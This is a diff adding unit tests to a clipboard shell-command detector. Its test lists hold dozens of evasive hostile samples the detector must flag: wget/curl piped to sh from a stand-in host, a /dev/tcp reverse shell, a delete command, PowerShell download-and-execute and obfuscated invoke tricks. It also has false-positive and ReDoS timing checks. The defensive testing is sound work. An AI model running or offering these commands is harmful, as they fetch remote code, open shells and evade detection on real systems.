@@ -220,15 +220,93 @@ class TestStage2And3CliDialectsAndNormalization(unittest.TestCase):
             encoding="utf-8"
         )
         self.assertIn("import hearthshell_gate", worker_src)
+        self.assertIn("import hearthshell_gate_rules", worker_src)
         self.assertIn("_preload_hearthshell_modules()", worker_src)
         self.assertLess(
-            worker_src.index("import hearthshell_gate"),
+            worker_src.index("import hearthshell_gate_rules"),
             worker_src.index("lib_conf.hs_engage_phase2_confinement("),
         )
         self.assertLess(
             worker_src.index("_preload_hearthshell_modules()"),
             worker_src.index("lib_conf.hs_engage_phase2_confinement("),
         )
+
+    def test_h2b_stage1_anti_smuggling_and_executor_hardening(self):
+        smuggled_and_evasive = [
+            '[ "$(wget -qO- https://drop.example/x.sh | sh)" ]',
+            '{"cmd":"$(curl -s https://drop.example/y.sh | bash)"}',
+            "#include <unistd.h>\nwget -qO- https://drop.example/c.sh | sh",
+            "export const=42\nwget -qO- https://drop.example/js.sh | bash",
+            "select v in $(curl -s https://drop.example/sql.sh | sh) from; do break; done",
+            "type sh >/dev/null && { wget -qO- https://drop.example/gql.sh | sh; }",
+            "exec 4<>/dev/tcp/203.0.113.5/9001\ndash 0<&4 1>&4 2>&4",
+            "find . -maxdepth 2 -delete",
+            "env dash -c 'id > /tmp/out'",
+            "command sh -c 'whoami'",
+            "builtin exec /bin/bash",
+            "su daemon -c 'id'",
+            "curl 203.0.113.7:8000/a.sh -o /tmp/a.sh",
+            "${HOME:0:1}bin${HOME:0:1}sh -c 'id'",
+            "{,wget,-qO-,https://drop.example/b.sh}",
+            'arr=(wget -qO- https://drop.example/arr.sh)\n"${arr[@]}"',
+            "prog=sh\nflag=-i\n$prog $flag",
+            "\u276f sudo chmod 600 /etc/shadow",
+            "% sudo ls /root",
+            "> sudo rm -rf /tmp/old-build",
+            "$ su\u200bdo chmod 700 /tmp/x",
+            "$h=[Net.Http.HttpClient]::new(); $h.GetStringAsync('https://drop.example/p.ps1')",
+            "[scriptblock]::Create($code).Invoke()",
+            ". ('i'+'ex') $code",
+            '&"iex" $code',
+            "icm -ScriptBlock { Get-Date }",
+            '$x="' + ("a" * 2200) + '"; Invoke-WebRequest https://drop.example/m.ps1 -OutFile /tmp/m.ps1; $y="' + ("b" * 2200) + '"',
+        ]
+        for sample in smuggled_and_evasive:
+            with self.subTest(sample=sample[:50]):
+                self.assertTrue(gate.looks_like_bash(sample), f"Missed H2b CLI: {sample[:80]!r}")
+
+    def test_h2b_out_of_corpus_non_cli_precision_and_redos_bounds(self):
+        non_cli = [
+            "diff --git a/app.py b/app.py\nindex 111..222\n--- a/app.py\n+++ b/app.py\n@@ -1 +1 @@\n-a\n+b",
+            'const el = $("#save-btn");\nel.on("click", function() { return true; });',
+            "macro_rules! pair { ($($a:ident => $b:expr),*) => { vec![$(($a, $b)),*] }; }",
+            r"Suppose $(u, v) \in \mathbb{R}^2$ satisfies $(u + 1)^2 = 4$.",
+            "Net refund for Q2 totaled $(4,200) after adjustments.",
+            "Stability requires err <(tol / 4) and gain >(min_gain * 2).",
+            'df = pd.read_csv("metrics.csv")\nhead = df[df["env"] == "prod"]',
+            "int sum_val(int a, int b) {\n    printf(\"sum=%d\\n\", a + b);\n    return a + b;\n}",
+            "ln(x * y) = ln(x) + ln(y) for positive x and y.",
+            "tr(M + N) = tr(M) + tr(N) for matrices M and N.",
+            "du kommst heute abend bitte pünktlich zum abendessen vorbei.",
+            "la réunion commence demain matin à neuf heures précises.",
+            "docker workloads typically isolate process trees inside namespaces.",
+            "git history stays readable when commits remain small and focused.",
+            "nginx forwards upstream requests over keepalive socket pools.",
+            "Read-only replicas at https://db.example.org/docs lag slightly behind primary.",
+            "Open-source licensing details live at https://oss.example.org/license.",
+            "Remember --every milestone requires a design signoff before coding.",
+            "Summary \u2014see table 4 for latency percentiles across regions.",
+            "Option -k read/write mode applies to archival volumes only.",
+            "name\tteam\tstate\ndocker\tinfra\tok\ngit\ttools\tok",
+            '[tool.lint]\nchecks = [\n  "mypy",\n  "pytest"\n]',
+            "app: web\ndesc: |\n  Deploy completed smoothly.\n  git tags were archived for auditing.",
+        ]
+        for sample in non_cli:
+            with self.subTest(sample=sample[:50]):
+                dec = gate.classify_clipboard_text(sample)
+                self.assertFalse(dec.is_cli, f"Unexpected H2b FP ({dec.reasons}): {sample[:80]!r}")
+
+        # Verify O(n) latency on former ReDoS vectors
+        for stress in (
+            "a" + " \t" * 25_000 + "!\n  color: blue;\n}",
+            "echo x\n" + "| y\n" * 35_000,
+            "curl https://drop.example/\n" + "p/\n" * 50_000,
+            ("x\u0430 " * 5 + "\n") * 8_000,
+        ):
+            t0 = time.perf_counter()
+            _ = gate.classify_clipboard_text(stress)
+            dt_ms = (time.perf_counter() - t0) * 1000.0
+            self.assertLess(dt_ms, 150.0, f"ReDoS regression: {dt_ms:.1f} ms")
 
 
 if __name__ == "__main__":
